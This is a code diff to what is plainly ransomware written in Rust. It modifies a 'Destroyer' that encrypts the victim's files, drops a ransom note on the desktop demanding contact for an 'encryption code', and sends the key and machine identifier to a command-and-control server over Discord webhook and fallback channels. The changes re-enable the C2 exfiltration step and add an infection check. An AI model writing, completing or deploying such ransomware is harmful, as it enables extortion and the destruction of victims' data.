@@ -1,11 +1,11 @@
-#![windows_subsystem = "windows"]
+// #![windows_subsystem = "windows"]
 mod c2;
 mod pkg;
 mod gui;
 
 use crate::c2::c2_manager::{C2, ExfilPayload};
 use crate::c2::discord::DiscordChannel;
-use crate::c2::fallback::Fallback;
+use crate::c2::fallback::{self, Fallback};
 
 use eframe::egui::Color32;
 use eframe::egui::accesskit::Role::Switch;
@@ -98,7 +98,10 @@ impl Destroyer {
     }
 
     fn already_effected() -> bool {
-        false
+        match pkg::fallback_file() {
+            Some(path) => path.exists(),
+            None => false,
+        }
     }
 
     fn run(&mut self) {
@@ -119,24 +122,21 @@ impl Destroyer {
             self.encrypt(file);
         }
  
-        self.ransomeware_message_writer();
+        if self.counter.files_locked >= 1 {
+            self.ransomeware_message_writer();
+            self.send_to_c2();
+            let fallback_path = match pkg::fallback_file(){
+                Some(p) => p,
+                None => return,
+            };
+            self.encrypt(fallback_path);
+            // gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(252, 175, 242)).play_music().build_gui();
+        }
 
-        // Send key to c2 server
-        // self.send_to_c2();
-
-        // // Build ui
-        // gui::window::GUI_window::new(
-        //     self.exfil_payload.machine_identifier.clone(),
-        //     Color32::from_rgb(252, 175, 242),
-        // )
-        // .play_music()
-        // .build_gui();
     }
 
 
     fn encrypt(&mut self, file: PathBuf) {
-        // println!("file : {:?}" , file.clone().file_name());
-
         let file_size = pkg::file_size(&file);
         let mut  encryption_mode = EncryptionMode::get(file_size);
         let ext = pkg::get_file_extension(&file);
@@ -154,13 +154,10 @@ impl Destroyer {
         }
 
         self.counter.increment(file_size);
+        
     }
 
     fn ransomeware_message_writer(&self) {        
-        if self.counter.files_locked < 1 {
-            return;
-        }
-
         let desktop = match dirs::desktop_dir() {
             Some(path) => path,
             None => return,
@@ -170,20 +167,21 @@ impl Destroyer {
         let name = pkg::program_name();
 
         let ransomeware_file = desktop.join(format!("{}.txt", name));
-        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.`\nYour encryption code is: {}\n\n total encrypted files: {}\n\n total data size: {}", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
+        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.\nYour encryption code is: {}\n\ntotal encrypted files: {}\n\ntotal data size: {}mb", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
         let _ = std::fs::write(ransomeware_file, message);
     }
 
     fn send_to_c2(&self) {
         let mut payload = self.exfil_payload.clone();
         let mut c2 = C2::new();
-        let mut url = pkg::webhook_url();
 
-        if !url.is_empty() {
-            c2 = c2.with(Box::new(DiscordChannel { url: url.clone() }));
-        }
+        // let mut discord_url = pkg::webhook_url();
 
-        if let Some(path) = pkg::fallback_path() {
+        // if !discord_url.is_empty() {
+            // c2 = c2.with(Box::new(DiscordChannel { url: discord_url.clone() }));
+        // }
+
+        if let Some(path) = pkg::fallback_file() {
             c2 = c2.fallback(Box::new(Fallback { path }));
         }
 
@@ -191,7 +189,7 @@ impl Destroyer {
 
         c2.destroy();
         payload.destroy();
-        url.zeroize();
+        // discord_url.zeroize();
     }
 }
 
